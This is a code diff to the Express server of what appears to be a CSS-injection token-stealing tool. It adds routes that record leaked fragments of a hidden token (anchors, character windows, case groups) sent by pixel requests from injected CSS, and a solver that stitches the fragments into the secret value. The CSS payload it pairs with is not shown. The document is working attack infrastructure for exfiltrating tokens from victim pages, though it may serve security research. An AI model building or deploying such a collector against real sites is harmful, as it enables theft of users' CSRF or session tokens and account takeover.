@@ -1,12 +1,10 @@
 const express = require('express');
 const path = require('path');
 const crypto = require('crypto');
-const { stitchCharset } = require('./lib/stitch');
+const { stitch } = require('./lib/stitch');
 const { mountBlind } = require('./lib/blind-server');
-const { chunkRoute, validChunk } = require('./lib/chunks');
-const {
-  ANCHOR_LENGTH, CHARSETS, charsetOf, charsetName, windowSizeFor, windowShare, alphabetOf, foldWindows, caseBigramsIn,
-} = require('./public/payload');
+const { chunkRoute, validWindow, validGroup, validAnchor } = require('./lib/chunks');
+const { CHARSETS, charsetOf, charsetName, windowSizeFor, alphabetOf, probePlan } = require('./public/payload');
 
 const G = '\x1b[32m';
 const R = '\x1b[31m';
@@ -111,10 +109,13 @@ function buildConfig(userConfig) {
   // hex (default), or alnum/base64/base64url: see CHARSETS in public/payload.js.
   const charset = charsetName(userConfig.charset);
   const cs = charsetOf(charset);
-  // Hex: 4-char windows give ~99% single-guess accuracy at 40 chars but ~4 MB
-  // of CSS; 3-char windows ~260–280 KB, but longer tokens often come back as
+  // Hex: 4-char windows give ~99% single-guess accuracy at 40 chars for ~1.4 MB
+  // of CSS; 3-char windows ~250 KB, but longer tokens often come back as
   // candidates. Other charsets only offer 3-char windows.
   const windowSize = windowSizeFor(charset, userConfig.windowSize);
+  // Other charsets: match the windows' letter case exactly. The payload is ~2.5
+  // times the size, but far fewer long tokens are ambiguous.
+  const exact = cs.cased && userConfig.exact === true;
   // How a hidden input's requests reach a rendering element: the root via
   // html:has() (`has`, default), which survives a hidden element sitting next
   // to the input, or the next sibling (`sibling`). Ignored for anchors.
@@ -143,16 +144,6 @@ function buildConfig(userConfig) {
   const startContext = userConfig.startSelector ? userConfig.startSelector.slice(-contextLength) : '';
   const endContext = userConfig.endSelector ? userConfig.endSelector.slice(0, contextLength) : '';
 
-  // Windows in the known text around the token (e.g. "bac" in "callback")
-  // will leak too, and so will its case pairs; the solver treats them as
-  // expected leftovers.
-  const contextChunks = new Set();
-  const contextCasePairs = new Set();
-  for (const str of [valuePrefix, userConfig.endSelector || '', sampleExtra]) {
-    for (const w of foldWindows(str, cs, windowSize)) contextChunks.add(w);
-    for (const p of caseBigramsIn(str, cs)) contextCasePairs.add(p);
-  }
-
   return {
     config: {
       selector: userConfig.selector,
@@ -168,10 +159,12 @@ function buildConfig(userConfig) {
       tokenLength,
       windowSize,
       charset,
+      exact,
       hostMode,
     },
-    contextChunks,
-    contextCasePairs,
+    // Windows in this text (e.g. "bac" in "callback") will leak too; the solver
+    // treats them as expected leftovers.
+    known: [valuePrefix, userConfig.endSelector, sampleExtra].filter(Boolean),
   };
 }
 
@@ -185,17 +178,16 @@ const PORT = 3000;
 const SETTLE_MS = Number(process.env.FRAG_SETTLE_MS ?? 1000);
 
 function emptyState() {
-  return { start: null, end: null, chunks: new Set(), pairs: new Set(), lastAt: 0, dirty: true, cached: null };
+  return { start: [], startSeen: [0, 0], end: [], base: new Set(), groups: new Set(), lastAt: 0, dirty: true, cached: null };
 }
 
-let currentConfig, contextChunks, contextCasePairs, tokenLength, state;
+let currentConfig, plan, known, state;
 
 function applyConfig(userConfig) {
   const result = buildConfig(userConfig);
   currentConfig = result.config;
-  contextChunks = result.contextChunks;
-  contextCasePairs = result.contextCasePairs;
-  tokenLength = currentConfig.tokenLength;
+  known = result.known;
+  plan = probePlan(currentConfig);
   state = emptyState();
 }
 
@@ -212,38 +204,45 @@ app.post('/api/config', (req, res) => {
   console.log(`${D}attribute: ${currentConfig.attribute}${X}`);
   console.log(`${D}length: ${currentConfig.tokenLength}${X}`);
   console.log(`${D}charset: ${currentConfig.charset}${X}`);
-  console.log(`${D}window: ${currentConfig.windowSize}${X}`);
+  console.log(`${D}window: ${currentConfig.windowSize}${currentConfig.exact ? ' (exact case)' : ''}${X}`);
   if (currentConfig.tag === 'input') console.log(`${D}host: ${currentConfig.hostMode}${X}`);
   console.log('');
   res.json(currentConfig);
 });
 
+// The first or last two chars, once both have arrived.
+const anchorOf = chars => (chars[0] && chars[1] ? chars[0] + chars[1] : null);
+const VALID = { s: validAnchor, e: validAnchor, g: validGroup, w: validWindow };
+
 function record(t, c, res, next) {
-  // Routes accept any chunk-like path; only what the current payload can
-  // send is recorded (which also bounds memory).
-  const length = t === 'm' ? currentConfig.windowSize : t === 'c' ? 2 : ANCHOR_LENGTH;
-  if (!validChunk(currentConfig.charset, t, c, length)) return next();
+  // Routes accept any chunk-like path; only what the current payload can send
+  // is recorded (which also bounds memory).
+  if (!VALID[t](plan, c)) return next();
   const now = Date.now();
   // A quiet gap means the previous burst is over. A different start while one
   // is in progress means a second extraction began right after the first
   // (the start is normally the first request of a burst).
-  const newStart = t === 's' && state.start && state.start !== c;
+  const newStart = t === 's' && state.start[c[0]] && state.start[c[0]] !== c[1];
   if (now - state.lastAt > SETTLE_MS || newStart) {
+    // Two tokens can share one of their first two chars. If that one has come
+    // in again, it belongs to the new extraction.
+    const other = 1 - c[0];
+    const shared = newStart && state.startSeen[other] > 1 ? state.start[other] : undefined;
     state = emptyState();
+    if (shared) state.start[other] = shared;
     console.log(`\n${G}--- new extraction ---${X}`);
   }
-  if (t === 's') {
-    state.start = c;
-    console.log(`${D}start:${X} ${c}`);
-  } else if (t === 'e') {
-    state.end = c;
-    console.log(`${D}end:${X}   ${c}`);
-  } else if (t === 'c') {
-    state.pairs.add(c);
-    console.log(`${D}case pair #${state.pairs.size}:${X} ${c}`);
+  if (t === 's' || t === 'e') {
+    const chars = t === 's' ? state.start : state.end;
+    chars[c[0]] = c[1];
+    if (t === 's') state.startSeen[c[0]]++;
+    if (anchorOf(chars)) console.log(`${D}${t === 's' ? 'start:' : 'end:  '}${X} ${anchorOf(chars)}`);
+  } else if (t === 'g') {
+    state.groups.add(parseInt(c, 36));
+    console.log(`${D}group #${state.groups.size}:${X} ${c}`);
   } else {
-    state.chunks.add(c);
-    console.log(`${D}chunk #${state.chunks.size}:${X} ${c}`);
+    state.base.add(c);
+    console.log(`${D}chunk #${state.base.size}:${X} ${c}`);
   }
   state.lastAt = now;
   state.dirty = true;
@@ -252,10 +251,11 @@ function record(t, c, res, next) {
 
 // Leak routes come before the static files so each pixel skips a disk lookup.
 // Paths only match chunk-like segments of the lengths a payload can use.
-for (const t of ['s', 'e', 'c']) {
+for (const t of ['s', 'e']) {
   app.get(`/${t}/:c(${chunkRoute(2, 2)})`, (req, res, next) => record(t, req.params.c, res, next));
 }
-app.get(`/:c(${chunkRoute(3, 4)})`, (req, res, next) => record('m', req.params.c, res, next));
+app.get('/g/:c([0-9a-z]{1,4})', (req, res, next) => record('g', req.params.c, res, next));
+app.get(`/:c(${chunkRoute(2, 3)})`, (req, res, next) => record('w', req.params.c, res, next));
 mountBlind(app, { settleMs: SETTLE_MS, pixel: PIXEL });
 
 app.use(express.static(path.join(__dirname, 'public')));
@@ -265,24 +265,19 @@ app.get('/api/token', (req, res) => {
   // `settled` marks a burst that is over without giving a token, so clients can
   // stop waiting for one.
   const quiet = Date.now() - state.lastAt >= SETTLE_MS;
-  if (!state.start) {
-    const settled = state.lastAt > 0 && quiet;
-    return res.json({ status: 'waiting', start: null, end: state.end, chunks: state.chunks.size, settled });
+  const progress = {
+    start: anchorOf(state.start), end: anchorOf(state.end), chunks: state.base.size + state.groups.size,
+  };
+  if (!progress.start) {
+    return res.json({ status: 'waiting', ...progress, settled: state.lastAt > 0 && quiet });
   }
-  if (!quiet) {
-    return res.json({ status: 'partial', start: state.start, end: state.end, chunks: state.chunks.size });
-  }
+  if (!quiet) return res.json({ status: 'partial', ...progress });
   if (!state.dirty && state.cached) {
     return res.json(state.cached);
   }
-  const result = stitchCharset({ ...state, chunks: [...state.chunks], pairs: [...state.pairs] }, {
-    charset: charsetOf(currentConfig.charset),
-    windowSize: currentConfig.windowSize,
-    share: windowShare(currentConfig),
-    tokenLength,
-    context: contextChunks,
-    caseContext: contextCasePairs,
-  });
+  const result = progress.end && stitch({
+    starts: [progress.start], ends: [progress.end], base: state.base, groups: state.groups,
+  }, { ...currentConfig, known });
   if (result) {
     if (result.candidates) {
       const more = result.truncated ? '+' : '';
@@ -301,13 +296,7 @@ app.get('/api/token', (req, res) => {
       caseUnresolved: result.caseUnresolved,
     };
   } else {
-    state.cached = {
-      status: 'partial',
-      start: state.start,
-      end: state.end,
-      chunks: state.chunks.size,
-      settled: true,
-    };
+    state.cached = { status: 'partial', ...progress, settled: true };
   }
   state.dirty = false;
   res.json(state.cached);
